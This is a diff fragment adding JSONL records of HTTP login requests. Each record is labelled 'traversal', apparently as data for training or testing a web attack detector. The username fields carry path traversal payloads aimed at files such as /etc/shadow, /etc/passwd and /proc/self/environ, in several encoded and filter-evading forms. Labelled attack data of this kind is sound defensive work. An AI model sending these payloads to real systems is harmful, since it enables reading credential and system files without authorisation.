+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../../../etc/shadow\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"..\\\\..\\\\Windows\\\\win.ini\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"..\\\\..\\\\..\\\\boot.ini\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"/etc/passwd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"....//....//etc/passwd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"%2e%2e%2f%2e%2e%2fetc%2fpasswd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"..%2F..%2Fetc%2Fpasswd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"..%5c..%5cWindows%5cwin.ini\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"%252e%252e%252fetc%252fpasswd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../../var/log/apache2/access.log\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../proc/self/environ\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../../../etc/hosts\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"..\\\\..\\\\..\\\\Users\\\\Administrator\\\\desktop.ini\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
